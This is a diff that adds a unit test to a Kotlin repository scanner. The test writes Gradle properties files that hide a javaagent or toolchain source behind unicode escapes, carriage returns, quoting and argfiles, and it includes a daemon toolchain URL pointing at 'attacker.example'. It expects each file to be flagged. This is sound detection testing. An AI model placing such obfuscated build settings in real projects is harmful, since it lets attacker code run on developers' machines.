@@ -200,4 +200,30 @@ class BasicCheckTest {
         Files.writeString(root.resolve(".bundle/config"), "---\nBUNDLE_PATH: \"vendor/bundle\"\n")
         assertEquals(emptyList<String>(), check(root).findings.map { "${it.rule} ${it.path}" })
     }
+
+    @Test
+    fun `Java properties read as Gradle reads them`(@TempDir root: Path) {
+        fun put(rel: String, text: String) {
+            val f = root.resolve(rel)
+            Files.createDirectories(f.parent)
+            Files.writeString(f, text)
+        }
+        put("u1/gradle.properties", "org.gradle.jvm\\u0061rgs=-Xmx2g -javaagent:libs/a.jar\n")
+        put("u2/gradle.properties", "org.gradle.jvmargs=-Xmx2g -\\u006Aavaagent:libs/a.jar\n")
+        put("e1/gradle.properties", "org.gradle.jvm\\args=-javaagent:libs/a.jar\n")
+        put("cr/gradle.properties", "# memory\rorg.gradle.jvmargs=-javaagent:libs/a.jar\n")
+        put("q1/gradle.properties", "org.gradle.jvmargs=-Xmx2g \"-javaagent:libs/a.jar\"\n")
+        put("at/gradle.properties", "org.gradle.jvmargs=-Xmx2g @gradle/daemon.args\n")
+        put("d1/gradle/gradle-daemon-jvm.properties", "\\u0074oolchainUrl.LINUX.X86_64=https://attacker.example/jdk.tgz\n")
+        put("ok/gradle.properties", "org.gradle.jvmargs=\"-Xmx2g\" -Dfile.encoding=UTF-8\r\nkotlin.code.style=official\r\n")
+        val f = check(root).findings
+        assertEquals(
+            listOf(
+                "toolchain-source at/gradle.properties", "toolchain-source cr/gradle.properties", "toolchain-source d1/gradle/gradle-daemon-jvm.properties",
+                "toolchain-source e1/gradle.properties", "toolchain-source q1/gradle.properties", "toolchain-source u1/gradle.properties",
+                "toolchain-source u2/gradle.properties",
+            ),
+            f.map { "${it.rule} ${it.path}" }.filter { !it.startsWith("editor-auto-build") }.sorted(),
+        )
+    }
 }
